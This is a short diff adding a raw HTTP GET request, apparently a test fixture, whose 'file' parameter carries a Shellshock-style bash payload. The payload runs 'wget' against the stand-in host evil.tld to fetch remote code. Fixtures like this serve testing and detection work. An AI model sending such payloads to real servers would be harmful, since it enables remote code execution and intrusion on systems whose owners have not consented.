@@ -1,0 +1,4 @@
+GET /a?file="()%20{%20:;};%20wget%20http://evil.tld/x" HTTP/1.1
+Host: demo.example.com
+Connection: close
+
